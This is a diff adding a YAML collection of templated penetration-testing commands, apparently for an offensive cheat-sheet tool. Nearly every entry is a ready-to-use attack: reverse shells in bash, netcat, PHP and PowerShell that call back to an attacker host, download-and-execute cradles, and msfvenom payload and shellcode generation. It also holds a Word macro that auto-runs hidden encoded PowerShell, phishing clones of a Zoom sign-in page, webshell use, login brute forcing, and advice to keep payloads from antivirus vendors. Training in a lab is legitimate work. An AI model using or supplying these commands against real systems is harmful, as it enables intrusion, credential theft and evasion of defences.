@@ -1,0 +1,408 @@
+# -----------------------------------------------------------------------
+# SHELLS - listeners
+# -----------------------------------------------------------------------
+- id: nc-listener
+  category: shells
+  title: Netcat listener
+  description: Start a Netcat listener on Kali to catch an incoming reverse shell.
+  roles: []
+  inputs: { port: "4444" }
+  command: nc -lvnp {{port}}
+
+# -----------------------------------------------------------------------
+# SHELLS - Linux reverse shells
+# -----------------------------------------------------------------------
+- id: bash-reverse-shell
+  category: shells
+  title: Bash reverse shell
+  description: Bash /dev/tcp reverse shell one-liner (wrap in bash -c when run via sh).
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: bash -c "bash -i >& /dev/tcp/{{attacker}}/{{port}} 0>&1"
+
+- id: mkfifo-nc-reverse-shell
+  category: shells
+  title: mkfifo + nc reverse shell
+  description: Named-pipe reverse shell for when nc lacks -e
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: mkfifo /tmp/f; nc {{attacker}} {{port}} < /tmp/f | /bin/bash > /tmp/f
+
+- id: nc-e-reverse-shell
+  category: shells
+  title: Netcat -e reverse shell
+  description: Reverse shell via nc with command execution (if -e is supported).
+  roles: [attacker]
+  inputs: { port: "6666" }
+  command: nc -nv {{attacker}} {{port}} -e /bin/bash
+
+- id: php-oneliner-reverse-shell
+  category: shells
+  title: PHP reverse shell one-liner
+  description: PHP snippet (e.g. for a webshell/upload) that spawns a bash reverse shell.
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: <?php exec("/bin/bash -c 'bash -i >& /dev/tcp/{{attacker}}/{{port}} 0>&1'"); ?>
+
+# -----------------------------------------------------------------------
+# SHELLS - Windows/PowerShell reverse shells
+# ------------------------------------------------------------------------
+- id: powershell-reverse-shell-oneliner
+  category: shells
+  title: PowerShell TCP reverse shell
+  description: Self-contained PowerShell reverse shell one-liner (base64-encode for -enc delivery).
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: >-
+    $client = New-Object System.Net.Sockets.TCPClient("{{attacker}}",{{port}});$stream
+    = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes,
+    0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName
+    System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 |
+    Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "> ";$sendbyte =
+    ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+
+- id: powercat-download-reverse-shell
+  category: shells
+  title: Powercat download-cradle reverse shell
+  description: Download Powercat from your web server and open a reverse shell (Windows).
+  roles: [attacker]
+  inputs: { port: "4444" }
+  command: IEX (New-Object System.Net.Webclient).DownloadString("http://{{attacker}}/powercat.ps1");powercat -c {{attacker}} -p {{port}} -e powershell
+
+- id: fetch-powercat
+  category: shells
+  title: Fetch powercat.ps1 to Kali
+  description: Download the Powercat script to host it for a reverse shell.
+  roles: []
+  inputs: {}
+  command: wget https://raw.githubusercontent.com/besimorhino/powercat/master/powercat.ps1 -O powercat.ps1
+
+# -----------------------------------------------------------------------
+# SHELLS - msfvenom payload generation
+# ------------------------------------------------------------------------
+- id: msfvenom-list-payloads
+  category: shells
+  title: msfvenom list payloads
+  description: List available msfvenom payloads to pick the right one.
+  roles: []
+  inputs: {}
+  command: msfvenom --list payloads
+
+- id: msfvenom-windows-exe
+  category: shells
+  title: msfvenom Windows reverse-shell EXE
+  description: Generate a Windows reverse-shell executable to host and run on the target.
+  roles: [attacker]
+  inputs: { payload: "windows/x64/shell_reverse_tcp", port: "443", outfile: "payload.exe" }
+  command: msfvenom -p {{payload}} LHOST={{attacker}} LPORT={{port}} -f exe -o {{outfile}}
+
+# -----------------------------------------------------------------------
+# FILE TRANSFER / web server hosting
+# ------------------------------------------------------------------------
+- id: python-http-server
+  category: file-transfer
+  title: Python HTTP server
+  description: Serve the current directory over HTTP to deliver files/exploits (sudo for port 80).
+  roles: []
+  inputs: { port: "80" }
+  command: python3 -m http.server {{port}}
+
+- id: wget-download-target
+  category: file-transfer
+  title: wget download (Linux target)
+  description: Pull a file from your Kali web server onto a Linux target.
+  roles: [attacker]
+  inputs: { file: "payload" }
+  command: wget http://{{attacker}}/{{file}}
+
+- id: powershell-downloadstring-iex
+  category: file-transfer
+  title: PowerShell download cradle (IEX)
+  description: Download and execute a script in memory on a Windows target.
+  roles: [attacker]
+  inputs: { file: "powercat.ps1" }
+  command: IEX(New-Object System.Net.WebClient).DownloadString('http://{{attacker}}/{{file}}')
+
+- id: powershell-downloadfile
+  category: file-transfer
+  title: PowerShell DownloadFile (Windows)
+  description: Download a file to disk on a Windows target from your Kali web server.
+  roles: [attacker]
+  inputs: { file: "payload.exe", dest: "C:\\Users\\Public\\payload.exe" }
+  command: (New-Object System.Net.WebClient).DownloadFile('http://{{attacker}}/{{file}}', '{{dest}}')
+
+# -----------------------------------------------------------------------
+# EXPLOITS - locating public exploits
+# ------------------------------------------------------------------------
+- id: update-exploitdb
+  category: exploits
+  title: Update exploitdb/searchsploit
+  description: Update the local Exploit-DB archive before an engagement
+  roles: []
+  inputs: {}
+  command: sudo apt update && sudo apt install exploitdb
+
+- id: searchsploit-search
+  category: exploits
+  title: searchsploit search
+  description: Search the local Exploit-DB archive by keywords (case-insensitive, any order)
+  roles: []
+  inputs: { terms: "remote smb microsoft windows" }
+  command: searchsploit {{terms}}
+
+- id: searchsploit-title
+  category: exploits
+  title: searchsploit title-only search
+  description: Restrict the search to the exploit title to cut false positives.
+  roles: []
+  inputs: { terms: "Sync Breeze Enterprise 10.0.28" }
+  command: searchsploit -t {{terms}}
+
+- id: searchsploit-mirror
+  category: exploits
+  title: searchsploit copy exploit (-m)
+  description: Copy an exploit into the current directory by path or EDB-ID for editing.
+  roles: []
+  inputs: { id: "42341" }
+  command: searchsploit -m {{id}}
+
+- id: searchsploit-path
+  category: exploits
+  title: searchsploit show path (-p)
+  description: Show the full local path of an exploit by EDB-ID
+  roles: []
+  inputs: { id: "42341" }
+  command: searchsploit -p {{id}}
+
+- id: firefox-exploit-dork
+  category: exploits
+  title: Search exploits via browser dork
+  description: Open a search for a product's exploits limited to exploit-db.com
+  roles: []
+  inputs: { software: "Microsoft Edge" }
+  command: firefox --search "{{software}} site:exploit-db.com"
+
+- id: grep-nse-exploits
+  category: exploits
+  title: Find exploit NSE scripts
+  description: List Nmap NSE scripts that perform exploitation.
+  roles: []
+  inputs: {}
+  command: grep Exploits /usr/share/nmap/scripts/*.nse
+
+- id: cewl-wordlist
+  category: exploits
+  title: CeWL wordlist from site
+  description: Crawl a website to build a custom password wordlist.
+  roles: [target]
+  inputs: { outfile: "wordlist.txt" }
+  command: cewl http://{{target}}/ -w {{outfile}}
+
+- id: patator-http-login-brute
+  category: exploits
+  title: Patator HTTP login brute (CSRF)
+  description: Brute-force a CSRF-protected login, grabbing a fresh token per attempt and filtering by response length.
+  roles: [target]
+  inputs: { path: "project/index.php/login", emails: "emails.txt", wordlist: "wordlist.txt", failclen: "116" }
+  command: |
+    patator http_fuzz \
+      url=http://{{target}}/{{path}} \
+      method=POST \
+      body='login[_csrf_token]=_TOKEN_&login[email]=FILE0&login[password]=FILE1&http_referer=' \
+      0={{emails}} \
+      1={{wordlist}} \
+      before_urls=http://{{target}}/{{path}} \
+      before_egrep='_TOKEN_:name="login\[_csrf_token\]"[^>]*value="([^"]*)"' \
+      accept_cookie=1 \
+      follow=0 \
+      -x ignore:clen={{failclen}}
+
+- id: curl-webshell-urlencode
+  category: exploits
+  title: curl webshell (url-encoded cmd)
+  description: Run commands through an uploaded webshell, auto URL-encoding the command.
+  roles: [target]
+  inputs: { path: "project/uploads/users/420919-backdoor.php", cmd: "whoami" }
+  command: curl http://{{target}}/{{path}} --data-urlencode "cmd={{cmd}}"
+
+- id: curl-verify-webshell
+  category: exploits
+  title: curl verify PHP webshell
+  description: Confirm code execution on an uploaded PHP shell (-k ignores a self-signed cert).
+  roles: [target]
+  inputs: { path: "uploads/shell.php", cmd: "whoami" }
+  command: curl -k "http://{{target}}/{{path}}?cmd={{cmd}}"
+
+# -----------------------------------------------------------------------
+# EXPLOITS - fixing / compiling exploit code
+# -----------------------------------------------------------------------
+- id: install-mingw
+  category: exploits
+  title: Install mingw-w64 cross-compiler
+  description: Install the cross-compiler to build Windows PE exploits on Kali.
+  roles: []
+  inputs: {}
+  command: sudo apt install mingw-w64
+
+- id: cross-compile-mingw
+  category: exploits
+  title: Cross-compile Windows exploit (mingw)
+  description: Compile a C exploit to a Windows EXE on Kali; -lws2_32 links Winsock.
+  roles: []
+  inputs: { source: "42341.c", output: "syncbreeze_exploit.exe" }
+  command: i686-w64-mingw32-gcc {{source}} -o {{output}} -lws2_32
+
+- id: run-windows-exe-wine
+  category: exploits
+  title: Run Windows exploit via Wine
+  description: Execute a cross-compiled Windows binary from Kali using Wine.
+  roles: []
+  inputs: { exe: "syncbreeze_exploit.exe" }
+  command: wine {{exe}}
+
+- id: msfvenom-c-badchars
+  category: exploits
+  title: msfvenom C shellcode (bad chars)
+  description: Generate C-format reverse-shell shellcode, encoded and excluding bad characters, for a buffer overflow.
+  roles: [attacker]
+  inputs: { port: "443", badchars: "\\x00\\x0a\\x0d\\x25\\x26\\x2b\\x3d" }
+  command: msfvenom -p windows/shell_reverse_tcp LHOST={{attacker}} LPORT={{port}} EXITFUNC=thread -f c -e x86/shikata_ga_nai -b "{{badchars}}"
+
+- id: msfvenom-python-badchars
+  category: exploits
+  title: msfvenom Python shellcode (bad chars)
+  description: Generate Python-format reverse-shell shellcode excluding bad characters for a buffer overflow.
+  roles: [attacker]
+  inputs: { port: "443", badchars: "\\x00\\x7e\\x2b\\x26\\x3d\\x25\\x3a\\x22\\x0a\\x0d\\x20\\x2f\\x5c\\x2e" }
+  command: msfvenom -p windows/shell_reverse_tcp LHOST={{attacker}} LPORT={{port}} EXITFUNC=thread -f python -b "{{badchars}}"
+
+# -----------------------------------------------------------------------
+# CLIENT-SIDE
+# -----------------------------------------------------------------------
+- id: exiftool-metadata
+  category: client-side
+  title: ExifTool metadata recon
+  description: Read document metadata (author, software, OS) to profile the target.
+  roles: []
+  inputs: { file: "brochure.pdf" }
+  command: exiftool -a -u {{file}}
+
+- id: gobuster-filetype
+  category: client-side
+  title: Gobuster filetype hunt
+  description: Brute-force a site for documents of a given extension to harvest for metadata.
+  roles: [target]
+  inputs: { ext: "pdf", wordlist: "/usr/share/wordlists/dirb/big.txt" }
+  command: gobuster dir --url http://{{target}} --extensions {{ext}} --wordlist {{wordlist}}
+
+- id: wget-clone-site
+  category: client-side
+  title: Clone a login page (wget)
+  description: Mirror a site's page and assets flat for a credential-phishing clone.
+  roles: []
+  inputs: { url: "https://zoom.us/signin" }
+  command: wget -E -k -K -p -e robots=off -nd "{{url}}"
+
+- id: singlefile-clone-site
+  category: client-side
+  title: Clone a page (SingleFile CLI)
+  description: Capture a rendered page into one HTML file (handles JS-heavy pages wget can't).
+  roles: []
+  inputs: { url: "https://zoom.us/signin", out: "signin.html" }
+  command: single-file "{{url}}" {{out}} --browser-executable-path /usr/bin/chromium
+
+- id: word-macro-powercat
+  category: client-side
+  title: Word VBA macro (Powercat reverse shell)
+  description: AutoOpen/Document_Open VBA macro that runs a base64 PowerShell cradle; paste chunked base64 into Str.
+  roles: []
+  inputs: {}
+  command: |
+    Sub AutoOpen()
+        MyMacro
+    End Sub
+
+    Sub Document_Open()
+        MyMacro
+    End Sub
+
+    Sub MyMacro()
+        Dim Str As String
+        Str = Str + "powershell.exe -nop -w hidden -enc <BASE64_CHUNK_1>"
+        Str = Str + "<BASE64_CHUNK_2>"
+        CreateObject("Wscript.Shell").Run Str
+    End Sub
+
+- id: vba-chunk-base64
+  category: client-side
+  title: Chunk base64 for VBA (Python)
+  description: Split a base64 payload into <=255-char VBA string concatenations (255-char literal limit).
+  roles: []
+  inputs: { n: "50" }
+  command: |
+    str = "powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwA..."
+    n = {{n}}
+    for i in range(0, len(str), n):
+        print("Str = Str + " + '"' + str[i:i+n] + '"')
+
+# -----------------------------------------------------------------------
+# AV EVASION
+# -----------------------------------------------------------------------
+- id: msfvenom-psh-reflection
+  category: av-evasion
+  title: msfvenom psh-reflection payload
+  description: Generate a PowerShell-reflection payload with randomized names for in-memory injection.
+  roles: [attacker]
+  inputs: { port: "443" }
+  command: msfvenom -p windows/shell_reverse_tcp LHOST={{attacker}} LPORT={{port}} -f psh-reflection
+
+- id: ps-inmemory-injection-template
+  category: av-evasion
+  title: PowerShell in-memory injection template
+  description: VirtualAlloc/CreateThread/memset skeleton; append psh-reflection shellcode where marked.
+  roles: []
+  inputs: {}
+  command: |
+    $code = '
+    [DllImport("kernel32.dll")]
+    public static extern IntPtr VirtualAlloc(IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+    [DllImport("kernel32.dll")]
+    public static extern IntPtr CreateThread(IntPtr lpThreadAttributes, uint dwStackSize, IntPtr lpStartAddress, IntPtr lpParameter, uint dwCreationFlags, IntPtr lpThreadId);
+
+    [DllImport("msvcrt.dll")]
+    public static extern IntPtr memset(IntPtr dest, uint src, uint count);';
+
+    <place shellcode here>
+
+- id: get-execution-policy
+  category: av-evasion
+  title: Get PowerShell execution policy
+  description: Check the current user's PowerShell execution policy.
+  roles: []
+  inputs: {}
+  command: Get-ExecutionPolicy -Scope CurrentUser
+
+- id: set-execution-policy
+  category: av-evasion
+  title: Set execution policy Unrestricted
+  description: Allow script execution for the current user so a bypass script can run.
+  roles: []
+  inputs: {}
+  command: Set-ExecutionPolicy -ExecutionPolicy Unrestricted -Scope CurrentUser
+
+- id: run-ps-bypass-script
+  category: av-evasion
+  title: Run script with ExecutionPolicy Bypass
+  description: Run a single PowerShell script bypassing execution policy without changing it globally.
+  roles: []
+  inputs: { script: "bypass.ps1" }
+  command: powershell -ExecutionPolicy Bypass -File .\{{script}}
+
+- id: virustotal-vs-kleenscan
+  category: av-evasion
+  title: Scan payload (Kleenscan not VirusTotal)
+  description: Reminder to test payloads on Kleenscan.com (no vendor sharing) rather than VirusTotal, which distributes samples to AV vendors.
+  roles: []
+  inputs: {}
+  command: "# Upload to https://kleenscan.com instead of VirusTotal; disable Defender sample submission on test VMs"
